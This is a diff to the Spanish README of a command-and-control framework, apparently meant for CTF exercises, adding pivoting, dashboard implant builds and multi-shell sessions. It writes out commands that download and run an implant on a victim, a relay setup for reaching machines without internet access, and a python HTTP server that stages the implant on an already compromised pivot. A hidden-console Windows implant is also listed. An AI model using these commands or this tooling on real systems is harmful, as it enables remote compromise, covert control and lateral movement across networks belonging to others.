@@ -28,7 +28,14 @@ Servidor C2 (Ubuntu)          Víctima Linux
 | Dashboard (WebSocket live) | ✅ Funciona | Navegador → `http://IP:8080` |
 | Implant Linux (binario estático) | ✅ Funciona | `implant_linux_amd64`, sin deps |
 | Implant Windows (.exe, sin consola) | ✅ Funciona | `implant_windows_amd64.exe`, sin deps |
-| Pivote / relay | 🔲 Pendiente | Sprint 3 |
+| Pivote / relay (TCP forwarder) | ✅ Funciona | Botón `⚡ Start Relay` en dashboard |
+| Build implant desde dashboard | ✅ Funciona | Botón `🔨 BUILD` → compila en servidor → wget desde víctima |
+| Delete de sesiones | ✅ Funciona | Botón × en cada sesión |
+| Vista de topología (mapa) | ✅ Funciona | Botón ⬡ TOPOLOGY en topbar |
+| **Múltiples shells por sesión** | ✅ Funciona | Barra de tabs `[shell-1][shell-2][+]` — cada tab independiente |
+| **CWD persistente** (`cd` persiste) | ✅ Funciona | El implant trackea directorio actual — mostrado en badge del tab |
+| **Servidor local desde pivot** | ✅ Funciona | Botón `📡 Deploy` → descarga implant a /tmp + `python3 http.server` |
+| **Advertencia SSH interactivo** | ✅ Funciona | Detecta `ssh ` y muestra aviso sobre bloqueo |
 
 ---
 
@@ -80,20 +87,29 @@ C:\Users\Public\implant.exe
 
 ---
 
-## PASO 1 — Configurar tu IP pública
+## PASO 1 — Configurar `config.json`
 
-**Solo hay un lugar donde configurar la IP: la variable `C2_URL` al compilar.**
+Edita el archivo `config.json` en la raíz del proyecto **una sola vez**:
 
-Tu IP pública es la IP del servidor Ubuntu que tiene el C2. El implant compilado
-tiene esa IP bakeada dentro — no necesita ningún archivo de config en la víctima.
-
-```bash
-# Averiguar tu IP pública desde el servidor Ubuntu:
-curl -s ifconfig.me
-# Ejemplo: 203.0.113.42
-
-# Esa IP se usa como C2_URL en el paso 3 (compilación).
+```json
+{
+  "public_ip": "203.0.113.42",
+  "port": 8080,
+  "api_key": "CTF_API_KEY_2024",
+  "admin_password": "mi_password_seguro"
+}
 ```
+
+| Campo | Descripción |
+|-------|-------------|
+| `public_ip` | IP pública del servidor Ubuntu (`curl -s ifconfig.me`) |
+| `port` | Puerto del servidor C2 (default 8080) |
+| `api_key` | Clave bakeada en los implants al compilar |
+| `admin_password` | Contraseña del dashboard — protege `/api/config` y el acceso al panel |
+
+> **`admin_password` ≠ `api_key`** — son independientes. Los implants usan `api_key`. El operador usa `admin_password` para entrar al dashboard.
+
+Con esto configurado, el dashboard pre-rellena automáticamente el modal de build con la URL correcta. No hay que escribir la IP en ningún otro lugar.
 
 ---
 
@@ -336,6 +352,50 @@ El implant:
 
 ---
 
+## Pivote — Acceder a redes internas
+
+### Escenario
+```
+Internet         Red interna
+C2 Ubuntu ←── Machine A (pivot) ←── Machine B (sin internet)
+```
+Machine B no puede llegar al C2, pero sí puede llegar a Machine A.
+
+### Paso a paso
+
+**1. Activar relay en Machine A** (ya comprometida, implant corriendo):
+
+Desde el dashboard, selecciona la sesión de Machine A y envía:
+```
+__relay__:9090
+```
+El implant abre el puerto 9090 en Machine A y redirige todo el tráfico al C2.
+El dashboard muestra: `⚡ Relay active on :9090 → http://C2_IP:8080`
+
+**2. Compilar implant para Machine B desde el dashboard:**
+
+Click en `🔨 BUILD` en el topbar:
+- OS: Linux (o Windows)
+- Arch: amd64
+- C2 URL: `http://MACHINE_A_INTERNAL_IP:9090` ← IP interna del pivot, no la del C2
+  - Si el relay está activo, aparece automáticamente como opción "Quick fill"
+- Click `BUILD →` (compila en el servidor Ubuntu, ~5-10s)
+- El dashboard muestra el comando wget listo para copiar
+
+**3. Ejecutar en Machine B** — envía el comando wget a la sesión de Machine A:
+```bash
+# El dashboard genera esto automáticamente, solo copia y pega:
+wget http://C2_IP:8080/files/implant_linux_amd64 -O /tmp/implant && chmod +x /tmp/implant && /tmp/implant
+```
+> El binario `implant_linux_amd64` ahora apunta a Machine A:9090, no al C2 directamente.
+
+**4. Machine B aparece en el dashboard.** Para marcarla como pivotada:
+- Selecciona la sesión de Machine B
+- Click en `↪ Set Pivot` → selecciona Machine A como relay
+- El mapa de topología (`⬡ TOPOLOGY`) muestra la jerarquía visualmente
+
+---
+
 ## Flujo operacional
 
 ```
@@ -403,8 +463,45 @@ alpac2/
 
 ---
 
+## Funcionalidades avanzadas — Sprint 4
+
+### Múltiples shells por sesión (tabs)
+Cada sesión tiene una barra de tabs en el terminal. El operador puede abrir tantos shells paralelos como necesite:
+- `[shell-1] [shell-2] [+]` — botón `+` para nueva terminal, `×` para cerrarla
+- Cada tab tiene su propio historial de comandos (↑↓)
+- Cada tab mantiene su propio directorio de trabajo
+
+### CWD persistente — `cd` recuerda el path
+El problema: cada comando se ejecuta en un subprocess nuevo, `cd /tmp` no afecta al siguiente.
+
+**Solución:** el implant envuelve cada comando en `cd <cwd> && { cmd; }; printf CWD_ACTUAL`. El servidor trackea el CWD en `tab_states`. La siguiente tarea ya parte desde el directorio correcto. El tab badge muestra el CWD actual en tiempo real.
+
+### Serve implant desde pivot (máquinas sin internet)
+Escenario: Machine B no tiene acceso al C2, pero sí puede llegar a Machine A (pivot).
+
+Botón `📡 Deploy` en la sesión del pivot:
+1. Selecciona qué binario servir + puerto HTTP
+2. Click "Enviar a sesión" → envía automáticamente:
+   ```bash
+   wget http://C2_IP:8080/files/implant_linux_amd64 -O /tmp/implant_srv && chmod +x /tmp/implant_srv
+   cd /tmp && nohup python3 -m http.server 8888 2>/dev/null &
+   ```
+3. El modal muestra el comando listo para ejecutar en Machine B:
+   ```bash
+   wget http://PIVOT_IP:8888/implant_srv -O /tmp/implant && chmod +x /tmp/implant && /tmp/implant
+   ```
+
+### SSH interactivo — advertencia automática
+Cuando el operador escribe `ssh user@host`, el dashboard detecta el patrón y muestra:
+> ⚠ Comando SSH interactivo detectado. Puede bloquearse. → Usa `ssh -N -f -L` para tunnels background, o ⚡ Relay.
+
+El comando se envía igual — el operador decide si proceder.
+
+---
+
 ## Sprints
 
 - [x] Sprint 1 — Servidor + implant Linux (binario estático) + Dashboard
 - [x] Sprint 2 — Implant Windows (.exe, sin consola, cross-compile desde Ubuntu)
-- [ ] Sprint 3 — Sistema de pivote/relay
+- [x] Sprint 3 — Pivote/relay, delete sesiones, mapa de topología
+- [x] Sprint 4 — Múltiples tabs, CWD persistente, deploy desde pivot, ANSI stripping, SSH warning
